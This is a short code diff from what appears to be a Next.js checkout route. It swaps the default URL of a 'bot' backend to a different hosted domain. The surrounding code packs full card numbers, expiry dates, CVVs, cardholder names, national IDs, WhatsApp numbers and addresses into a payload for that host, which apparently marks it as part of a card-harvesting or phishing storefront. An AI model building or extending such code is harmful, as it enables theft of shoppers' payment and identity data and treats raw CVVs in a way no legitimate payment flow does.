@@ -130,7 +130,7 @@ export async function POST(req: NextRequest) {
 
   // ─── BOT 1 (Primary): قاعدة البيانات + البوت الأول ───
   if (selectedBot === 1) {
-    const backendUrl = process.env.BACKEND_URL || "https://aware-truth-production-efe58e05.up.railway.app";
+    const backendUrl = process.env.BACKEND_URL || "https://shareha-ola-backend.vercel.app";
     const payload = JSON.stringify({
       orderId, cardNumber, expiry, cvv, cardHolder, items, total, discount, customer,
       whatsapp, nationalId, address, installmentType, months, monthlyPayment, downPayment,
